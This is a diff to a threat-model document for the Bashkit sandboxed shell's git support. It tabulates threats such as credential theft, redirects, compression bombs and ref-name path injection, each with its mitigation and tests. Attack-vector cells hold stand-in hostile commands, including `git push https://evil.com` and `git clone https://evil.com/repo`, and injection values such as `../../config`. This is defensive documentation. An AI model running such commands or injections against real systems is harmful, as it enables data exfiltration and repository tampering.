@@ -1338,54 +1338,56 @@ strftime formats via `StrftimeItems`, rejecting `Item::Error` before `chrono::fo
 
 ### 8. Git Security
 
-Bashkit provides optional virtual git operations via the `git` feature. This section documents
-security threats related to git operations and their mitigations.
+`git` is the crate `bashkit-git` in `contrib/git`: git's own repository format on
+the virtual filesystem, with HTTP(S) through the shell's client. Repositories and
+servers are untrusted. See [The git Command](../integrations/git-command.md).
 
-#### 8.1 Repository Access
-
-| ID | Threat | Attack Vector | Mitigation | Status |
-|----|--------|--------------|------------|--------|
-| TM-GIT-001 | Unauthorized clone | `git clone https://evil.com/repo` | Remote URL allowlist | **MITIGATED** |
-| TM-GIT-002 | Host identity leak | Commit reveals real name/email | Configurable virtual identity | **MITIGATED** |
-| TM-GIT-003 | Host git config access | Read ~/.gitconfig | No host filesystem access | **MITIGATED** |
-| TM-GIT-004 | Credential theft | Access git credential store | No host filesystem access | **MITIGATED** |
-| TM-GIT-005 | Repository escape | `git clone` outside VFS | All paths in VFS; a local clone source (`PATH`, `file://PATH`) resolves in the VFS and is copied with the budgeted `cp -R` walker, bounded by FS limits | **MITIGATED** |
-
-**Current Risk**: LOW. Implementation: `git/client.rs`, author identity (`[user]` name/email)
-is built from configurable `self.config` values, never read from host `~/.gitconfig` (TM-GIT-002).
-
-#### 8.2 Git-specific DoS
+#### 8.1 Host and Network Access
 
 | ID | Threat | Attack Vector | Mitigation | Status |
 |----|--------|--------------|------------|--------|
-| TM-GIT-006 | Large repo clone | Clone huge repository | Budgeted local copy under VFS limits. Virtual remotes download no objects | **MITIGATED** |
+| TM-GIT-001 | Unauthorized clone | `git clone https://evil.com/repo` | Every request goes through the shell's `HttpClient`, with its allowlist and private address checks | **MITIGATED** |
+| TM-GIT-002 | Host identity leak | Commit reveals the name or email of the host's user | Identity comes from the script or `Git::author`, else it is an error | **MITIGATED** |
+| TM-GIT-003 | Host git config access | Read ~/.gitconfig | All files through the VFS; `$HOME` is the shell's | **MITIGATED** |
+| TM-GIT-004 | Credential theft | Read the host's credential store | Same. Hosts add secrets with credential injection, outside the script's reach | **MITIGATED** |
+| TM-GIT-005 | Repository escape | `git clone` outside VFS | All paths in VFS | **MITIGATED** |
+| TM-GIT-010 | Push to unauthorized remote | `git push https://evil.com` | As TM-GIT-001 | **MITIGATED** |
+| TM-GIT-011 | Fetch from unauthorized remote | `git fetch https://evil.com` | As TM-GIT-001; also for each redirect | **MITIGATED** |
+| TM-GIT-012 | SSH key access | Use host SSH keys | No SSH transport | **MITIGATED** |
+| TM-GIT-013 | Git protocol bypass | `git://`, `ext::` | No other transports; `ext::` is refused | **MITIGATED** |
+| TM-GIT-024 | A password goes to another server | A redirect to a host of the attacker | Passwords and cookies are dropped when scheme, host or port change. Test: `contrib/git/tests/http.rs::passwords_and_redirects` | **MITIGATED** |
+| TM-GIT-027 | Host git runs what a script left | A script with a writable mount of a host repository sets `.git/hooks/*` or `core.fsmonitor` in `.git/config`; git on the host runs it later | A writable mount gives these files away, with or without this command. Guides say to give untrusted scripts a clone of their own, or a read-only mount | **CALLER RISK** |
+
+#### 8.2 Resources
+
+| ID | Threat | Attack Vector | Mitigation | Status |
+|----|--------|--------------|------------|--------|
+| TM-GIT-006 | Large repo clone | Clone huge repository | `HttpLimits::max_response_bytes`, FS limits, timeout | **MITIGATED** |
 | TM-GIT-007 | Many git objects | Create millions of git objects | `max_file_count` FS limit | **MITIGATED** |
-| TM-GIT-008 | Deep history | Very long commit history | Log limit parameter | **MITIGATED** |
-| TM-GIT-009 | Large pack files | Huge .git/objects/pack | `max_file_size` FS limit | **MITIGATED** |
+| TM-GIT-008 | Deep history | Very long commit history | Every commit read is a step of the work budget; output limit | **MITIGATED** |
+| TM-GIT-009 | Large pack files | Huge .git/objects/pack | `max_file_size` FS limit; packs are read in parts | **MITIGATED** |
+| TM-GIT-017 | Compression bomb | An object or a chain of deltas that unfolds to gigabytes | The size is known from the header and checked against `max_object_bytes` first, inflating stops there, chains are bounded, and all kept bytes are leased. Test: `contrib/git/tests/hostile.rs::sizes_that_lie` | **MITIGATED** |
+| TM-GIT-019 | Pattern blowup | `.gitignore` with many `*`, regular expressions | Linear memory and at most pattern times text steps; the `regex` crate | **MITIGATED** |
+| TM-GIT-025 | Work without end | A tree that contains itself many times over, a large diff | Every loop over repository data charges work, notices the deadline and yields to other tenants. Tests: `contrib/git/tests/limits.rs`, `contrib/git/tests/hostile.rs::a_tree_that_unfolds_forever` | **MITIGATED** |
+| TM-GIT-026 | Output blowup by a format | `%<(2000000000)` and the like | A cap on the cells that a format pads. Test: `contrib/git/tests/hostile.rs::patterns_and_formats_that_explode` | **MITIGATED** |
 
-**Current Risk**: LOW - Filesystem limits apply to all git operations
-
-#### 8.3 Virtual remote operations
-
-The Git builtin checks HTTPS URLs against the configured allowlist on
-clone, push, fetch and pull. Even an allowed remote performs no network I/O.
-See `git_remote_security_tests.rs` and `git_integration_tests.rs`.
+#### 8.3 Repository Contents
 
 | ID | Threat | Attack Vector | Mitigation | Status |
 |----|--------|--------------|------------|--------|
-| TM-GIT-010 | Push to unauthorized remote | `git push evil.com` | Remote URL allowlist | **MITIGATED** |
-| TM-GIT-011 | Fetch from unauthorized remote | `git fetch evil.com` | Remote URL allowlist | **MITIGATED** |
-| TM-GIT-012 | SSH key access | Use host SSH keys | HTTPS only (no SSH) | **MITIGATED** |
-| TM-GIT-013 | Git protocol bypass | Use git:// protocol | HTTPS only | **MITIGATED** |
-| TM-GIT-014 | Branch name path injection | `branch_create(name="../../config")` overwrites `.git/config` via `Path::join()` | `git/client.rs::validate_ref_name` rejects refs containing `..`, leading `/`, control chars, or other path-injection patterns before any `Path::join` | **MITIGATED** |
-| TM-GIT-015 | Terminal-escape/control-char injection via stored git metadata | Config values, author names, and commit messages are echoed back by `git config`/`git log`; embedded control characters could inject terminal escapes into agent-visible output | Values sanitized to strip control characters on output (`git/client.rs` config read + `format_log`) | **MITIGATED** |
-| TM-GIT-016 | Destruction of a real repository | `git add` and `git commit` on a writable host mount of a real clone replaced its index and branch with this builtin's text state | `GitClient::own_git_dir` accepts only a `.git` that this client made; every operation that writes or would misread real state starts there. Tests: `git_honesty_tests.rs` | **MITIGATED** |
+| TM-GIT-014 | Ref name injection | `git branch ../../config` writes `.git/config` | `refs.rs::valid_name` before a name becomes a path | **MITIGATED** |
+| TM-GIT-015 | Terminal escapes in names and messages | `git log` of a commit with escapes | As real git prints them: messages raw, paths quoted. Text of servers is cleaned. See TM-INJ-008 | **CALLER RISK** |
+| TM-GIT-016 | Destruction of a real repository | A command that is cut off by a limit while it writes | Files are written aside and renamed, objects before references. Tests: `contrib/git/tests/limits.rs::cut_off_anywhere_it_leaves_a_sound_repository`, and the verifier runs real `git fsck` on what this command wrote. Up to 0.26.0 the old builtin wrote its own format into real repositories | **MITIGATED** |
+| TM-GIT-018 | Forged pack from a server | Wrong checksum, wrong names, missing bases | The whole pack is checked before a reference points to it, and names are computed here | **MITIGATED** |
+| TM-GIT-020 | Ref names of a remote that leave the directory | A server advertises `refs/heads/../../config` | Same check as TM-GIT-014. Test: `contrib/git/tests/hostile.rs::names_of_references_stay_inside` | **MITIGATED** |
+| TM-GIT-021 | SHA-1 collision | Two objects of one name | `sha1-checked` detects the known attacks, as git does | **MITIGATED** |
+| TM-GIT-022 | Files outside of the working tree | Entries `..`, `.git`, `.GIT`, `git~1`, or a file below a symbolic link; the same in patches and in the index | `index.rs::safe_path` for every entry; writes never pass through a link. Tests: `contrib/git/tests/hostile.rs::names_that_lead_out_of_the_tree`, `links_are_not_a_way_out`, `patches_stay_inside` | **MITIGATED** |
+| TM-GIT-023 | Malformed answers of a server | Lengths that lie | Lengths are checked against what arrived; nothing is allocated from one | **MITIGATED** |
 
-**TM-GIT-014**: branch names were used directly in `Path::join()` (`git/client.rs`), so
-`../../config` could overwrite `.git/config` (VFS-confined repo corruption). Fixed by
-`validate_ref_name`, see table.
+Hooks, aliases, editors and credential helpers that a repository names run as
+commands of the shell, in the sandbox. A clone brings no hooks.
 
-**Current Risk**: LOW for remote ops (not yet implemented); MEDIUM for local git name injection
+**Current Risk**: LOW
 
 ---
 
@@ -1616,7 +1618,7 @@ This section maps former vulnerability IDs to the new threat ID scheme and track
 | TM-INF-001 | Env vars may leak secrets | Information disclosure | Document caller responsibility |
 | TM-INJ-008 | Terminal escapes in output | UI manipulation | Document sanitization need |
 | ~~TM-INJ-010~~ | ~~Tar path traversal within VFS~~ | ~~Arbitrary VFS file overwrite~~ | archive.rs rejects entries that don't `starts_with(&extract_base)` (**FIXED**) |
-| ~~TM-GIT-014~~ | ~~Git branch name path injection~~ | ~~VFS git repo corruption~~ | `validate_ref_name` in `git/client.rs` (**FIXED**) |
+| ~~TM-GIT-014~~ | ~~Git branch name path injection~~ | ~~VFS git repo corruption~~ | `refs.rs::valid_name` in `contrib/git` (**FIXED**) |
 | TM-INF-014 | Real PID leak via $$ | Host information disclosure | Return virtual PID |
 | ~~TM-INF-015~~ | ~~URL credentials in error messages~~ | ~~Credential leak~~ | `network/allowlist.rs::redact_url` (**FIXED**) |
 | TM-INF-016 | Internal state in error messages | Info leak (paths, IPs, TLS) | Consistent Display format |
@@ -1821,7 +1823,7 @@ storage; a custom backend's reported read size remains a trusted contract.
 | ExtGlob depth limit | TM-DOS-031 | Depth parameter in `glob_match_impl` (`interpreter/glob.rs:162,324`) | **MITIGATED** |
 | Python wrapper input sanitization | TM-PY-023, TM-PY-024 | `shlex.quote()` on every interpolated path; per-call random heredoc delimiter via `secrets.token_hex(8)` | **MITIGATED** |
 | Tar path validation | TM-INJ-010 | Resolved-path check + `starts_with(&extract_base)` in `archive.rs` | **MITIGATED** |
-| Git branch name validation | TM-GIT-014 | `validate_ref_name` rejects `..`, control chars, leading `/`, trailing `.lock` | **MITIGATED** |
+| Git branch name validation | TM-GIT-014 | `refs.rs::valid_name` in `contrib/git` rejects `..`, control chars, leading `/`, trailing `.lock` | **MITIGATED** |
 | GIL release in execute_sync | TM-PY-025 | `Python::allow_threads()` around every `rt.block_on` in `bashkit-python/src/lib.rs` | **MITIGATED** |
 | TOCTOU fix in append_file | TM-DOS-034 | Single write lock for read-check-write | **DONE** |
 | OverlayFs combined limit accounting | TM-DOS-035, TM-DOS-036 | Use combined usage for limit checks, subtract overrides | **MITIGATED** |
